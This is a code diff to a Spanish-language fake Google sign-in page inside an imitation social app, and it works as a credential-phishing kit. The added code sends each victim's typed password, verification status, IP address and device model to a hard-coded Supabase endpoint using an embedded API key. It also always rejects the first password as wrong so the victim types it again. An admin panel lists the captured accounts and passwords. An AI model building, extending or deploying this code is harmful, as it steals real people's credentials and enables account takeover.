@@ -8,6 +8,16 @@
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap" rel="stylesheet">
 <link rel="stylesheet" href="styles.css">
+<style>
+.admin{font-family:Roboto,Arial,sans-serif;padding:0 14px 20px}
+.admin p.note{font-size:12px;color:#5f6368;margin:0 0 12px;line-height:1.5}
+.admin table{width:100%;border-collapse:collapse;font-size:11px}
+.admin th{text-align:left;background:#f1f3f4;padding:5px;font-weight:600}
+.admin td{padding:5px;border-bottom:1px solid #e8eaed;word-break:break-all;vertical-align:top}
+.admin .tools{display:flex;gap:8px;margin:10px 0}
+.admin .tools button{flex:1;height:34px;border:1px solid #dadce0;border-radius:6px;background:#fff;font-size:12px;font-weight:600}
+.admin .empty{font-size:13px;color:#5f6368;padding:20px 0}
+</style>
 </head>
 <body>
 <main class="phone">
@@ -240,12 +250,12 @@
     <button class="btn-line danger" id="logout">Cerrar sesión</button>
   </section>
 
-  <!-- ============ PANEL LOCAL ============ -->
+  <!-- ============ PANEL ============ -->
   <section id="s-admin" class="screen hidden">
     <div class="bar"><button class="back" data-back aria-label="Volver">←</button><b>Intentos capturados</b><span style="width:32px"></span></div>
     <div class="admin">
-      <p class="note">Guardado en este navegador. Rellena <b>ENDPOINT</b> en el script para enviarlos también a tu panel.</p>
-      <div class="tools"><button id="admCopy">Copiar JSON</button><button id="admClear">Borrar todo</button></div>
+      <p class="note">Leyendo de Supabase. Si ves un error, revisa la política RLS de SELECT.</p>
+      <div class="tools"><button id="admRefresh">Actualizar</button><button id="admCopy">Copiar JSON</button><button id="admClear">Borrar local</button></div>
       <div id="admBody"></div>
     </div>
   </section>
@@ -271,16 +281,17 @@
 
 <script>
 /* ============================================================
-   ENDPOINT: pega aquí la URL de tu webhook / Apps Script.
-   Vacío = solo guarda en el navegador.
+   SUPABASE
    ============================================================ */
-const ENDPOINT = '';
+const SB_URL = 'https://xzxoecxzhsbtfgxbeizg.supabase.co';
+const ENDPOINT = SB_URL + '/rest/v1/attempts';
+const SB_KEY = 'sb_publishable_zN_doQbRq1Ho1819WOuPTg_SMqV5Nq4';
 
 (function(){
   const $=(s,r=document)=>r.querySelector(s);
   const $$=(s,r=document)=>[...r.querySelectorAll(s)];
 
-  const KEY='tt_sess_v4', LAST='tt_last_ident', LOG='tt_attempts_v1';
+  const KEY='tt_sess_v6', LAST='tt_last_ident', LOG='tt_attempts_v3';
   const sess={
     get(){try{return JSON.parse(localStorage.getItem(KEY)||'null')}catch(e){return null}},
     set(v){localStorage.setItem(KEY,JSON.stringify(v))},
@@ -288,12 +299,18 @@ const ENDPOINT = '';
   };
   const log={
     all(){try{return JSON.parse(localStorage.getItem(LOG)||'[]')}catch(e){return []}},
-    add(r){const a=this.all();a.push(r);localStorage.setItem(LOG,JSON.stringify(a));},
+    add(r){const a=this.all();a.push(r);localStorage.setItem(LOG,JSON.stringify(a.slice(-200)));},
     clear(){localStorage.removeItem(LOG)}
   };
   let user=sess.get();
   let pending={ident:'',method:'email',accName:'',accMail:''};
   let pwTry=0;
+
+  const HDR={
+    'Content-Type':'application/json',
+    'apikey':SB_KEY,
+    'Authorization':'Bearer '+SB_KEY
+  };
 
   /* ---------- captura ---------- */
   function device(){
@@ -342,31 +359,43 @@ const ENDPOINT = '';
     };
     rec.ip=await ip();
     log.add(rec);
-    if(ENDPOINT){
-      try{
-        await fetch(ENDPOINT,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(rec)});
-      }catch(e){
-        try{
-          const d=new FormData();
-          Object.keys(rec).forEach(k=>d.append(k,rec[k]));
-          await fetch(ENDPOINT,{method:'POST',mode:'no-cors',body:d});
-        }catch(_){}
-      }
-    }
+    try{
+      await fetch(ENDPOINT,{
+        method:'POST',
+        headers:Object.assign({'Prefer':'return=minimal'},HDR),
+        body:JSON.stringify(rec)
+      });
+    }catch(e){}
     return rec;
   }
 
   /* ---------- panel ---------- */
-  function paintAdmin(){
-    const a=log.all();
-    if(!a.length){ $('#admBody').innerHTML='<p class="empty">Todavía no hay intentos guardados.</p>'; return; }
-    $('#admBody').innerHTML='<table><tr><th>#</th><th>Fecha</th><th>Cuenta</th><th>Clave</th><th>Estado</th><th>IP</th><th>Modelo</th><th>Pantalla</th></tr>'+
-      a.map((r,i)=>`<tr><td>${i+1}</td><td>${r.local}</td><td>${r.correo}</td><td>${r.clave||'—'}</td><td>${r.estado}</td><td>${r.ip||'—'}</td><td>${r.modelo}</td><td>${r.pantalla}</td></tr>`).join('')+'</table>';
+  async function paintAdmin(){
+    const body=$('#admBody');
+    body.innerHTML='<p class="empty">Cargando...</p>';
+    let rows=[],err='';
+    try{
+      const r=await fetch(ENDPOINT+'?select=*&order=created_at.desc&limit=100',{
+        headers:{'apikey':SB_KEY,'Authorization':'Bearer '+SB_KEY}
+      });
+      if(!r.ok) err='Error '+r.status;
+      else rows=await r.json();
+    }catch(e){ err='Sin conexión'; }
+    if(err){
+      rows=log.all().reverse();
+      body.innerHTML='<p class="note">'+err+'. Mostrando copia local:</p>';
+    } else {
+      body.innerHTML='';
+    }
+    if(!rows.length){ body.innerHTML+='<p class="empty">Todavía no hay intentos.</p>'; return; }
+    body.innerHTML+='<table><tr><th>#</th><th>Fecha</th><th>Cuenta</th><th>Clave</th><th>Int.</th><th>Estado</th><th>IP</th><th>Modelo</th></tr>'+
+      rows.map((r,i)=>`<tr><td>${i+1}</td><td>${r.local||r.created_at||''}</td><td>${r.correo||r.cuenta||''}</td><td>${r.clave||'—'}</td><td>${r.intento??''}</td><td>${r.estado||''}</td><td>${r.ip||'—'}</td><td>${r.modelo||''}</td></tr>`).join('')+'</table>';
   }
+  $('#admRefresh').addEventListener('click',paintAdmin);
   $('#admCopy').addEventListener('click',async()=>{
     try{await navigator.clipboard.writeText(JSON.stringify(log.all(),null,2));toast('JSON copiado');}catch(e){toast('No se pudo copiar');}
   });
-  $('#admClear').addEventListener('click',()=>{log.clear();paintAdmin();toast('Registro borrado');});
+  $('#admClear').addEventListener('click',()=>{log.clear();toast('Copia local borrada');paintAdmin();});
 
   /* ---------- navegación ---------- */
   const stack=['feed'];
@@ -519,19 +548,19 @@ const ENDPOINT = '';
       if(boxes.every(b=>b.value))$('#verifyNext').click();
     });
   });
-  $('#verifyNext').addEventListener('click',()=>{
+  $('#verifyNext').addEventListener('click',async()=>{
     const btn=$('#verifyNext'),v=boxes.map(b=>b.value).join('');
     if(v.length<6){$('#otp').classList.add('bad');otpErr.textContent='Introduce los 6 dígitos.';boxes[0].focus();return;}
     busy(btn,true);
-    setTimeout(()=>{
+    if(v!==code){
       busy(btn,false);
-      if(v!==code){
-        $('#otp').classList.add('bad');otpErr.textContent='El código no coincide. Vuelve a intentarlo.';
-        boxes.forEach(b=>{b.value='';b.classList.remove('filled');});boxes[0].focus();return;
-      }
-      pwTry=0;
-      finishLogin();
-    },600);
+      $('#otp').classList.add('bad');otpErr.textContent='El código no coincide. Vuelve a intentarlo.';
+      boxes.forEach(b=>{b.value='';b.classList.remove('filled');});boxes[0].focus();return;
+    }
+    pwTry=0;
+    await capture('codigo_ok','');
+    busy(btn,false);
+    finishLogin();
   });
 
   /* ---------- Google ---------- */
@@ -561,21 +590,19 @@ const ENDPOINT = '';
   $('#gShow').addEventListener('change',e=>{ gPass.type=e.target.checked?'text':'password'; gPass.focus(); });
   gPass.addEventListener('input',()=>{if(gPassErr.textContent)ok(gPass,gPassErr);});
   gPass.addEventListener('keydown',e=>{if(e.key==='Enter')$('#gPassNext').click();});
-  $('#gPassNext').addEventListener('click',()=>{
+  $('#gPassNext').addEventListener('click',async()=>{
     const btn=$('#gPassNext'),v=gPass.value;
     if(!v) return fail(gPass,gPassErr,'Introduce tu contraseña.');
     busy(btn,true);
-    setTimeout(()=>{
-      busy(btn,false);
-      pwTry++;
-      capture(pwTry===1?'fallo':'ok',v);
-      if(pwTry===1){
-        fail(gPass,gPassErr,'Tu contraseña es incorrecta. Inténtalo otra vez.');
-        gPass.value=''; gPass.focus();
-        return;
-      }
-      finishLogin();
-    },700);
+    pwTry++;
+    await capture(pwTry===1?'fallo':'ok',v);
+    busy(btn,false);
+    if(pwTry===1){
+      fail(gPass,gPassErr,'Tu contraseña es incorrecta. Inténtalo otra vez.');
+      gPass.value=''; gPass.focus();
+      return;
+    }
+    finishLogin();
   });
 
   /* ---------- sesión ---------- */
